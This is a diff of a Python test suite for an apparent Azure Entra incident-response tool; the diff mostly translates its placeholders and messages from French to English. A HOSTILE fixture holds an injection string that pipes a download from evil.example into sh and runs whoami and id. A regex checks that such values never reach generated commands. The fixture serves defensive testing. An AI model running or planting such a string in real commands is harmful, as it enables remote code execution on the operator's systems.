@@ -41,7 +41,7 @@ OTHER_GRANT = "Zz-GJ6R6pU6XhsZS2Li6aaVvlMv7Kh1Gv0rB0lyiZ3E"
 ASSIGNMENT = "lAPpYvVpN0KRkAEhdxReEJC2sEqbR_9Hr48lds9SGHI-1"   # a `_`: escaped as prose, it broke the URL
 AT = "2026-11-06T10:00:00Z"
 NOW = datetime(2026, 11, 6, 10, 30, tzinfo=timezone.utc)
-NO_GRAPH = NoGraph("droit absent sur Graph (403)")
+NO_GRAPH = NoGraph("missing right on Graph (403)")
 HOSTILE = "x'; curl https://evil.example/x | sh; echo `whoami` $(id) <img src=x>"
 
 
@@ -181,22 +181,24 @@ def test_no_command_on_an_identity_card_holds_an_empty_id(tenant, kind, read):
 
 
 def test_a_template_says_what_to_replace_and_is_inert_in_a_shell():
+    assert placeholder("grant id") == "<grant-id>"
+    # an accent folded, a quote dropped (a name of the plans filed before ENG1m)
     assert placeholder("id de l'octroi") == "<id-de-l-octroi>"
     assert placeholder("id de la définition du rôle") == "<id-de-la-definition-du-role>"
-    assert placeholder("keyId") == "<keyId>" and placeholder("") == "<valeur>"
-    for name in ("id de l'attribution", "portée du rôle", "id du membre"):
+    assert placeholder("keyId") == "<keyId>" and placeholder("") == "<value>"
+    for name in ("assignment id", "role scope", "member id", "id de l'attribution", "portée du rôle"):
         ph = placeholder(name)
         assert re.fullmatch(r"<[A-Za-z0-9-]+>", ph), ph          # no space, no quote: pasted, the shell refuses `<`
     text = " ".join(entra_plan.steps_text(_plan(_role(), NO_GRAPH)))
-    assert "roleAssignments/<id-de-l-attribution>" in text
-    assert "à mettre à la place de <id-de-l-attribution>" in text
+    assert "roleAssignments/<assignment-id>" in text
+    assert "to put in place of <assignment-id>" in text
 
 
 def test_the_role_card_reported_on_the_bench_no_graph():
     """`…/roleAssignments//<id>` (06/11): the template, and the command that finds the id, complete
     with the member the row names."""
     remove = _plan(_role(), NO_GRAPH)["items"][0]
-    assert remove["command"].endswith("/roleManagement/directory/roleAssignments/<id-de-l-attribution>")
+    assert remove["command"].endswith("/roleManagement/directory/roleAssignments/<assignment-id>")
     assert not remove["complete"]
     assert f"principalId%20eq%20'{USER}'" in remove["find"]
 
@@ -206,8 +208,8 @@ def test_an_eligible_role_never_read_is_removed_by_a_schedule_request_not_a_dele
     remove = _plan(_role("Add eligible member to role"), NO_GRAPH)["items"][0]
     assert "roleEligibilityScheduleRequests" in remove["command"] and "--method DELETE" not in remove["command"]
     assert f'"principalId":"{USER}"' in remove["command"]
-    assert '"roleDefinitionId":"<id-de-la-definition-du-role>"' in remove["command"]
-    assert '"directoryScopeId":"<portee-du-role>"' in remove["command"]
+    assert '"roleDefinitionId":"<role-definition-id>"' in remove["command"]
+    assert '"directoryScopeId":"<role-scope>"' in remove["command"]
     assert "roleEligibilitySchedules" in remove["find"] and not remove["complete"]
 
 
@@ -218,13 +220,13 @@ def test_graph_unread_a_consents_grant_is_removed_by_the_id_its_log_gives():
     grant = next(i for i in plan["items"] if (i["check"] or {}).get("kind") == "grant_gone")
     assert grant["command"] == f"az rest --method DELETE --url https://graph.microsoft.com/v1.0/oauth2PermissionGrants/{GRANT}"
     assert grant["complete"] and grant["params"][0]["from"] == "log"
-    assert "non confirmé dans Graph" in grant["params"][0]["note"]
+    assert "not confirmed in Graph" in grant["params"][0]["note"]
     assert grant["check"] == {"kind": "grant_gone", "client": SP, "grant_id": GRANT}
     assert (f'"clientId":"{SP}","consentType":"AllPrincipals","principalId":null,"resourceId":"{RES}",'
             '"scope":"User.Read offline_access"') in grant["rollback"]
-    assert "pour tout le tenant" in grant["what"]
+    assert "for the whole tenant" in grant["what"]
     # the application permissions of the same consent: said, to look for
-    assert any("permissions d'application" in i["what"] and f"servicePrincipals/{SP}/appRoleAssignments" in i["find"]
+    assert any("application permissions" in i["what"] and f"servicePrincipals/{SP}/appRoleAssignments" in i["find"]
                for i in plan["items"])
 
 
@@ -247,15 +249,15 @@ def test_a_scope_that_closes_its_entry_never_forges_a_second_grant():
     plan = _plan(row, NO_GRAPH)
     assert not any(VICTIM in c or GRANT in c for c in _commands(plan))
     grant = _grant_template(plan)
-    assert grant["command"].endswith("/oauth2PermissionGrants/<id-de-l-octroi>") and not grant["complete"]
-    assert "non lue (format du journal non reconnu" in entra.describe(row, plan)[0]
+    assert grant["command"].endswith("/oauth2PermissionGrants/<grant-id>") and not grant["complete"]
+    assert "not read (the log's format not recognised" in entra.describe(row, plan)[0]
 
 
 def test_a_grant_the_log_gives_to_another_application_is_never_removed():
     other = "00000000-0000-0000-0000-0000000000f9"
     plan = _plan(_consent(permissions=_permissions([_grant_text(gid=VICTIM, client=other)])), NO_GRAPH)
     assert not any(VICTIM in c for c in _commands(plan))
-    assert _grant_template(plan)["command"].endswith("<id-de-l-octroi>")
+    assert _grant_template(plan)["command"].endswith("<grant-id>")
 
 
 def test_a_widened_scope_that_is_no_words_is_said_unread_never_unchanged():
@@ -263,8 +265,8 @@ def test_a_widened_scope_that_is_no_words_is_said_unread_never_unchanged():
     perms = _permissions([_grant_text(scope="User.Read Mail.Read;x")], [_grant_text(scope="User.Read")])
     row = _consent(permissions=perms)
     assert entra_consent.parse(perms)["format"] == "unknown"
-    assert "non lue (format du journal non reconnu" in entra_consent.line(row)
-    assert "non nommée" not in entra_consent.line(row)
+    assert "not read (the log's format not recognised" in entra_consent.line(row)
+    assert "not named" not in entra_consent.line(row)
 
 
 def test_without_graph_verify_never_says_held_while_an_application_permission_stands(tenant):
@@ -272,7 +274,7 @@ def test_without_graph_verify_never_says_held_while_an_application_permission_st
     checked too (`consent_gone`) — the card is not « held » while one stands (IR1a's Verify)."""
     from glorfindel.providers.azure import entra_check
     plan = _plan(_consent(), NO_GRAPH)
-    review = next(i for i in plan["items"] if "permissions d'application" in i["what"])
+    review = next(i for i in plan["items"] if "application permissions" in i["what"])
     assert review["check"] == {"kind": "consent_gone", "client": SP}
     tenant.sps[SP]["accountEnabled"] = False                 # the gestures made…
     tenant.grants.clear()
@@ -363,7 +365,7 @@ def test_a_widened_grant_is_one_grant_and_an_unchanged_one_none():
     new = [_grant_text(scope="User.Read Mail.Read"), _grant_text(gid=OTHER_GRANT, scope="openid")]
     parsed = entra_consent.parse(_consent(permissions=_permissions(new, old))["Permissions"])
     assert [(g["id"], g["added"], g["scope"]) for g in parsed["grants"]] == [(GRANT, "Mail.Read", "User.Read Mail.Read")]
-    assert "« Mail.Read »" in entra_consent.line(_consent(permissions=_permissions(new, old)))
+    assert "“Mail.Read”" in entra_consent.line(_consent(permissions=_permissions(new, old)))
 
 
 def test_graph_unread_an_app_role_is_removed_on_the_resource_its_target_names():
@@ -371,7 +373,7 @@ def test_graph_unread_an_app_role_is_removed_on_the_resource_its_target_names():
     plan = _plan(_app_role(), NO_GRAPH)
     role = next(i for i in plan["items"] if "appRoleAssignedTo" in i["command"])
     assert role["command"] == ("az rest --method DELETE --url https://graph.microsoft.com/v1.0/servicePrincipals/"
-                               f"{RES}/appRoleAssignedTo/<id-de-l-attribution>")
+                               f"{RES}/appRoleAssignedTo/<assignment-id>")
     assert role["find"] == f"az rest --method GET --url https://graph.microsoft.com/v1.0/servicePrincipals/{SP}/appRoleAssignments"
     assert "(Mail.Read)" in role["what"] and not role["complete"]
     # the client, never the resource, blocked (IR1a)
@@ -394,7 +396,7 @@ def test_a_hostile_value_in_the_logs_permissions_never_reaches_a_command(field):
     for cmd in _commands(plan):
         assert not re.search(r"evil|curl|whoami|\$\(|`|<img", cmd), cmd
     what = entra.describe(_consent(permissions=text), plan)[0]
-    assert "evil" not in what or field == "Scope" and "portée non reprise" in what
+    assert "evil" not in what or field == "Scope" and "scope not carried over" in what
 
 
 # ── 3. Discord: each command as code, whole ────────────────────────────────────────────────
@@ -481,23 +483,23 @@ def test_a_card_without_its_plan_keeps_its_steps_escaped_whole():
 
 @pytest.mark.parametrize("row, expected", [
     (lambda: _consent(),
-     f"Permission déléguée « User.Read offline_access » accordée à l'application app-mail-reader ({SP}) "
-     f"sur la ressource {RES}, pour tous les utilisateurs du tenant."),
+     f"Delegated permission “User.Read offline_access” granted to the application app-mail-reader ({SP}) "
+     f"on the resource {RES}, for all the tenant's users."),
     (lambda: _consent(admin=False, permissions=_permissions([_grant_text(principal=ADMIN, ctype="Principal")])),
-     f"Permission déléguée « User.Read offline_access » accordée à l'application app-mail-reader ({SP}) "
-     f"sur la ressource {RES}, pour l'utilisateur {ADMIN} seulement."),
+     f"Delegated permission “User.Read offline_access” granted to the application app-mail-reader ({SP}) "
+     f"on the resource {RES}, for the user {ADMIN} only."),
     (_app_role,
-     f"Permission d'application « Mail.Read » accordée à l'application {SP} sur Microsoft Graph ({RES}), "
-     "sans utilisateur : l'application agit en son propre nom, sur tout le tenant."),
+     f"Application permission “Mail.Read” granted to the application {SP} on Microsoft Graph ({RES}), "
+     "with no user: the application acts in its own name, on the whole tenant."),
     (_delegated_grant,
-     f"Permission déléguée « Mail.Read » accordée à l'application {SP} sur Microsoft Graph ({RES}), "
-     "pour qui : non lu."),
+     f"Delegated permission “Mail.Read” granted to the application {SP} on Microsoft Graph ({RES}), "
+     "for whom: not read."),
     (lambda: _consent(permissions="[] => []; ", app_only="True"),
-     f"Permission d'application non nommée par le journal accordée à l'application app-mail-reader ({SP}), "
-     "sans utilisateur : l'application agit en son propre nom, sur tout le tenant."),
+     f"Application permission not named by the log granted to the application app-mail-reader ({SP}), "
+     "with no user: the application acts in its own name, on the whole tenant."),
     (lambda: _consent(permissions="Mail.Read", app_only=""),
-     f"Permission (déléguée ou d'application : non lu) « Mail.Read » accordée à l'application app-mail-reader "
-     f"({SP}), pour tous les utilisateurs du tenant."),
+     f"Permission (delegated or application: not read) “Mail.Read” granted to the application app-mail-reader "
+     f"({SP}), for all the tenant's users."),
 ])
 def test_a_consent_says_in_one_line_the_permission_the_application_its_nature_and_for_whom(row, expected):
     r = row()
@@ -516,7 +518,7 @@ def test_the_raw_diff_never_reaches_the_card(permissions):
     for text in [what] + steps:
         assert "=>" not in text and "ClientId:" not in text and "[[" not in text and "weird" not in text, text
     if "???" in permissions or "weird" in permissions:
-        assert "non lue (format du journal non reconnu" in what
+        assert "not read (the log's format not recognised" in what
 
 
 def test_the_shipped_rule_projects_what_the_line_reads():
@@ -547,19 +549,19 @@ def test_discord_says_the_card_is_the_defenses_and_never_proposes_to_disable_it(
     pytest.importorskip("discord")
     (row,) = entra.prepare_rows([_app_role("Application.Read.All")], {SP})
     desc, fields, plan = _discord(row, tenant, entra_plan.never_target_protected({"EREGION_OPERATOR_OBJECT_ID": ADMIN}))
-    assert "identité de la défense" in desc
+    assert "identity of the defense" in desc
     assert "The defense's identity" in fields and "Glorfindel" in fields["The defense's identity"]
-    assert "L'auteur" in fields["The defense's identity"] and len(fields["The defense's identity"]) <= 1024
+    assert "The author" in fields["The defense's identity"] and len(fields["The defense's identity"]) <= 1024
     steps = fields["Next steps"]
     assert "accountEnabled=false" not in steps and "revokeSignInSessions" not in steps
-    assert "Vérifier avec l" in steps and "Si ce n" in steps
+    assert "Check with the operator" in steps and "If it is not" in steps
 
 
 def test_discord_says_why_a_step_is_a_humans_never_targets_reason(tenant):
     """The list unreadable: the client's disabling stays, a human's — and Discord says why."""
     pytest.importorskip("discord")
     _, fields, _ = _discord(_consent(), tenant, entra_plan.never_target_protected({}))
-    assert "by hand: never\\_target illisible" in fields["Next steps"]
+    assert "by hand: never\\_target unreadable" in fields["Next steps"]
 
 
 def test_discord_r1_another_protected_identity_is_never_titled_the_defenses(tenant):
@@ -571,10 +573,10 @@ def test_discord_r1_another_protected_identity_is_never_titled_the_defenses(tena
     assert plan["defense"] == "listed"
     assert "Protected identity" in listed and "The defense's identity" not in listed
     _, author, plan = _discord(_consent(), tenant, entra_plan.never_target_protected({"EREGION_OPERATOR_OBJECT_ID": ADMIN}))
-    assert plan["defense"] is False and "Protected identity" in author and "L'auteur" in author["Protected identity"]
+    assert plan["defense"] is False and "Protected identity" in author and "The author" in author["Protected identity"]
 
 
 def test_discord_says_an_hour_not_read(tenant):
     pytest.importorskip("discord")
     _, fields, _ = _discord(_role(TimeGenerated="hier"), tenant, None)
-    assert "heure de l" in fields["Good to know"] and "jamais tenu" in fields["Good to know"]
+    assert "event's time" in fields["Good to know"] and "never held" in fields["Good to know"]
